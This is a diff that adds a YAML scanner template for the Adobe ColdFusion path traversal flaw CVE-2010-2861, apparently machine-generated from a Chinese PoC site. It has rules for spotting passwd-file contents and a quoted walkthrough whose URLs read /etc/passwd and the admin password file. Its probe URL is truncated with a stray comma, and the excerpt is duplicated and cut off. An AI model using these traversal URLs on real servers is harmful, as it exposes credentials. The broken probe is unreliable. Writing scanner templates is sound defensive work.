@@ -1,0 +1,111 @@
+Id:
+VulnIde: 'vuln-Tss-19995'
+Name: 'AdobeColdFusion文件读取漏洞CVE-2010-2861'
+CVEId: 'CVE-2010-2861'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/CFIDE/administrator/enter.cfm，'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】AdobeColdFusion文件读取漏洞CVE-2010-2861
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EAdobe ColdFusion 文件读取漏洞 CVE-2010-2861%3C/h1%3E
+  %3Ch1%3EAdobe ColdFusion 文件读取漏洞 CVE-2010-2861%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3EAdobe ColdFusion是美国Adobe公司的一款动态Web服务器产品，其运行的CFML（ColdFusion Markup Language）是针对Web应用的一种程序设计语言。%3C/p%3E
+  %3Cp%3EAdobe ColdFusion 8、9版本中存在一处目录穿越漏洞，可导致未授权的用户读取服务器任意文件。%3C/p%3E
+  %3Ch2%3E环境搭建%3C/h2%3E
+  %3Cp%3EVulhub执行如下命令启动Adobe CouldFusion 8.0.1版本服务器：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Edocker-compose up -d
+  %3C/pre%3E
+  %3Cp%3E环境启动可能需要1~5分钟，启动后，访问http://your-ip:8500/CFIDE/administrator/enter.cfm，可以看到初始化页面，输入密码admin，开始初始化整个环境。%3C/p%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3E直接访问http://your-ip:8500/CFIDE/administrator/enter.cfm?locale=../../../../../../../../../../etc/passwd%00en，即可读取文件/etc/passwd%3C/p%3E
+  %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250524/1748102004969751.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E读取后台管理员密码http://your-ip:8500/CFIDE/administrator/enter.cfm?locale=../../../../../../../lib/password.properties%00en%3C/p%3E
+  %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250524/1748102004760587.png" alt="image"%3E%3C/p%3E
+  %3Cblockquote%3E
+  %3Cp%3E更新: 2024-07-18 19:30:26%3Cbr%3E
+  原文: %3Ca href="https://ww
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-61112）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=161112
+  https://file.xsssql.com/ueditor/php/upload/image/20250524/1748102004969751.png
+  https://file.xsssql.com/ueditor/php/upload/image/20250524/1748102004760587.png
+  https://www.yuque.com/mstir/xinyue-wiki/87907a261d9e87195a446830f2912513
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: AdobeColdFusion文件读取漏洞CVE-2010-2861
+    Description: |
+      【语料描述】AdobeColdFusion文件读取漏洞CVE-2010-2861
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EAdobe ColdFusion 文件读取漏洞 CVE-2010-2861%3C/h1%3E
+      %3Ch1%3EAdobe ColdFusion 文件读取漏洞 CVE-2010-2861%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3EAdobe ColdFusion是美国Adobe公司的一款动态Web服务器产品，其运行的CFML（ColdFusion Markup Language）是针对Web应用的一种程序设计语言。%3C/p%3E
+      %3Cp%3EAdobe ColdFusion 8、9版本中存在一处目录穿越漏洞，可导致未授权的用户读取服务器任意文件。%3C/p%3E
+      %3Ch2%3E环境搭建%3C/h2%3E
+      %3Cp%3EVulhub执行如下命令启动Adobe CouldFusion 8.0.1版本服务器：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Edocker-compose up -d
+      %3C/pre%3E
+      %3Cp%3E环境启动可能需要1~5分钟，启动后，访问http://your-ip:8500/CFIDE/administrator/enter.cfm，可以看到初始化页面，输入密码admin，开始初始化整个环境。%3C/p%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3E直接访问http://your-ip:8500/CFIDE/administrator/enter.cfm?locale=../../../../../../../../../../etc/passwd%00en，即可读取文件/etc/passwd%3C/p%3E
+      %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250524/1748102004969751.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E读取后台管理员密码http://your-ip:8500/CFIDE/administrator/enter.cfm?locale=../../../../../../../lib/password.properties%00en%3C/p%3E
+      %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250524/1748102004760587.png" alt="image"%3E%3C/p%3E
+      %3Cblockquote%3E
+      %3Cp%3E更新: 2024-07-18 19:30:26%3Cbr%3E
+      原文: %3Ca href="https://ww
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-61112）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-61112)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-61112). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
